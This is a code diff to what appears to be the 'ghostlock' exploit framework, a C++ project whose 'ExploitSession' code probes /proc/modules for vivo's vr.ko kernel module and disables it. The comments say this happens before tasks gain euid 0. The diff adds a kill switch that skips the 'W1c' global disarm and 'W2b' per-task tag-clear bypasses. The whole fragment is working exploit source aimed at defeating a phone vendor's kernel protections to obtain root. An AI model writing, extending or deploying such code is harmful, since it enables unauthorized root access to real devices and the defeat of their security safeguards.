@@ -118,7 +118,12 @@ namespace ghostlock::session::backend {
         /* /proc/modules probe (cached): is vivo's vr.ko (or a vr_* module)
          * loaded? Unreadable /proc/modules assumes loaded. Shared by the W1c
          * global disarm and the W2b per-task tag clear. */
-        int32_t vr_module_loaded() {
+        int32_t vr_module_loaded(ExploitSession &session) {
+            /* App-level kill switch (关闭 vr.ko 绕过): short-circuits the
+             * probe so W1c/W2b never run, whatever /proc/modules reports. */
+            if (session.vr_guard_disabled) {
+                return 0;
+            }
             static int32_t vr_needed = -1;
             if (vr_needed >= 0) {
                 return vr_needed;
@@ -261,7 +266,7 @@ namespace ghostlock::session::backend {
          * to the per-task bypass. Runs once, before any task holds euid 0. */
         template <class M>
         void w1c_neutralize_vr(ExploitSession &session) {
-            if (!vr_module_loaded()) {
+            if (!vr_module_loaded(session)) {
                 return;
             }
             const uint64_t image_offset = sys_exit_tp_funcs_image_cached();
@@ -336,7 +341,7 @@ namespace ghostlock::session::backend {
          * ------------------------------------------------------------------ */
             support::run_state::enter("w2b");
             {
-                const int32_t vr_needed = vr_module_loaded();
+                const int32_t vr_needed = vr_module_loaded(session);
 
                 int32_t vr_ok = 1;
                 if (vr_needed) {
